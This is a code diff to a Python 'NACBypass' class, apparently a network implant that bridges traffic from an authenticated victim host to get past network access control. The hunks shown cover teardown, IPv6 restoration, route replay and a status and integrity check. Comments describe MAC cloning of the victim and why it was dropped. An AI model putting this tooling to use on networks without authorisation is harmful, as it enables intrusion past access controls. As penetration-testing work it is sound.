-                back = now == self._mac_taken.lower()
-            else:
-                back = wrote           # sysfs unreadable: all there is
-            if back:
-                self._mac_taken = None
-            else:
-                self._teardown_left.append(
-                    "%s is wearing %s and not the %s this rung took it from"
-                    % (self.bridge,
-                       now or "an address nothing here can read",
-                       self._mac_taken))
+        # **No MAC to put back, and no bounce.** The bridge keeps its
+        # own MAC now -- `ip link set dev <bridge> address <victim>`
+        # took the authenticated host off the network entirely,
+        # measured at 100% packet loss against 0% either side of it --
+        # so there is nothing here to restore, no `ip link set down`,
+        # and none of the collateral that bounce needed guarding
+        # against: the bridge's own routes, the member devices' IPv6
+        # addresses and their `keep_addr_on_down` settings all stay
+        # where they are. The route ledger below is kept, because
+        # `configure_network`'s `ip route replace default` still
+        # displaces one.
+        self._adopt_displaced("stop")
+
 
         # **And the default routes this sequence displaced, last of the
         # three.** `ip route replace default` deleted one silently and
@@ -1471,35 +2730,41 @@ class NACBypass:
         # Only the legs that replayed are forgotten, so a later stop
         # tries the rest rather than nothing.
         self._route_displaced = kept
-        if self._keep_addr_was is not None:
-            # Each device back to **what it was**, which is not the same
-            # value for all of them: an operator who had already raised
-            # it on the bridge and not on its VLAN child is not asking a
-            # teardown to level the two.
+        # **And IPv6 goes back on the member ports.** See
+        # `apply_rewrite_rules`: it is turned off for the life of the
+        # bypass so that neither port can send a neighbour or multicast
+        # frame under its own MAC, which no rule of this rung's can
+        # reach. A value this teardown cannot restore is named, because
+        # an operator who finds IPv6 dead on a port needs to know why.
+        if self._ipv6_was:
             left = {}
-            for device, was in self._keep_addr_was.items():
-                if was is not None and not _keep_addr_write(device, was):
-                    logger.warning(
-                        "nac_bypass: %s could not be put back to %r, so this "
-                        "teardown has left its own setting on %s",
-                        _keep_addr_path(device), was, device)
-                    # The third sibling: its answer was read and warned
-                    # about and still did not reach the verdict.
-                    self._teardown_left.append(
-                        "%s is still this rung's setting and not the %r it "
-                        "had" % (_keep_addr_path(device), was))
-                    left[device] = was
-            # **Only the devices that failed are kept**, which is the
-            # rule the route loop below already follows. This was
-            # `= None` unconditionally, so the first stop was honest --
-            # `failed`, with every device named -- and then threw away
-            # the record of *what to put back*; a second stop answered
-            # `torn-down`, `phase: idle` and "has been torn down" over a
-            # bridge and every VLAN child still carrying this rung's
-            # IPv6 setting, with nothing left that could restore it.
-            # Measured across two stops, and the mutation that deletes
-            # this line survived 476 tests.
-            self._keep_addr_was = left or None
+            for device, was in sorted(self._ipv6_was.items()):
+                if _ipv6_write(device, was):
+                    continue
+                now = _ipv6_read(device)
+                if now == was:
+                    # The kernel already agrees, which is the answer
+                    # that settles it -- the write may have been
+                    # refused over a value that is already right.
+                    continue
+                left[device] = was
+                self._teardown_left.append(
+                    "IPv6 is still off on %s, which this rung turned off "
+                    "and cannot turn back on" % device)
+            self._ipv6_was = left or None
+
+        # **Nothing to put back here any more.** Two blocks stood in
+        # this place: one naming the devices whose `keep_addr_on_down`
+        # could not be read, and one restoring that setting. Both
+        # existed because this rung bounced the bridge to change its
+        # MAC, and `ip link set <bridge> down` drops the global IPv6
+        # addresses of the bridge and of every device that goes down
+        # with it. The bridge keeps its own MAC now and this sequence
+        # bounces nothing, so there is no setting to raise and none to
+        # restore. `watchdog.restart_bridge` still deletes and re-adds
+        # the bridge, and that hazard is its own; it is not this rung's
+        # to guard.
+
 
         # Re-enable EAPOL forwarding (was not flushed from filter table)
         #
@@ -1546,7 +2811,8 @@ class NACBypass:
             return
         self._phase = "idle"
         self._installed = False
-        logger.info("NAC bypass rules cleared, original MAC restored, bridge transparent")
+        logger.info("NAC bypass rules cleared, the bridge forwards "
+                    "untouched")
 
     @property
     def status(self) -> dict:
@@ -1554,6 +2820,58 @@ class NACBypass:
             "phase": self._phase,
             "victim_mac": self.victim_mac,
             "victim_ip": self.victim_ip,
-            "gateway_mac": self.gateway_mac,
-            "gateway_ip": self.gateway_ip,
+            # What DHCP said the router is, which is the only thing
+            # that ever points this implant off the segment.
+            "router": self._route_taken,
+            # **And what the kernel last said, which this had none
+            # of.** Measured: after `watchdog.restart_bridge` deleted
+            # and re-added the bridge -- lease, address and default
+            # route gone with it, and the six rules pointing at a MAC
+            # no device wore -- this answered `phase: active` with a
+            # router it had no route to, and nothing in the implant
+            # observed otherwise. Every field below is what `reconcile`
+            # read from the kernel on its last pass, so a reader can
+            # tell "working" from "was working once".
+            #
+            # `intact` is the whole question in one bool, and None
+            # until the first pass: no reading yet is not a verdict.
+            "address": self._address_taken,
+            "covered": list(self._covered),
+            "uncovered": list(self._uncovered),
+            "rules": self._rules_seen,
+            # Named rather than folded into `intact`, where it was
+            # redundant: a chain that could not be read contributes no
+            # rules, so the count already falls short of what this rung
+            # installed. An operator still needs to know *which* chain
+            # went unread -- `xtables` lock contention against this
+            # device's own sniffer is the ordinary cause.
+            "blind": list(self._sweep_blind),
+            "rekeyed": self._rekeyed,
+            "checked": self._reconciled_at,
+            "drift": list(self._drift),
+            "intact": self._intact(),
         }
+
+    def _intact(self):
+        """Is this rung still what it installed? None before the first pass.
+
+        Every term is the kernel's answer from `reconcile`'s last pass:
+        the four rules plus a pair per covered address are in the
+        chains, every address the bridge holds has its inbound pair,
+        and the address and route this rung uses are there. A chain
+        that could not be read needs no term of its own -- it
+        contributes no rules, so the count falls short by itself; it is
+        reported as `blind` instead. A `False` here with `phase == "active"` is exactly the
+        state that had no name before -- the bridge bounced, or the boot
+        re-randomised its MAC, and the record said the rung was working.
+        """
+        if self._reconciled_at is None:
+            return None
+        want = 4 + 2 * len(self._covered)
+        return bool(
+            self._rules_seen >= want
+            and not self._uncovered
+            and self._address_taken
+            and self._address_taken.split("/")[0] in self._covered
+            and self._route_taken
+            and self._routes_a_default_through(self._route_taken))
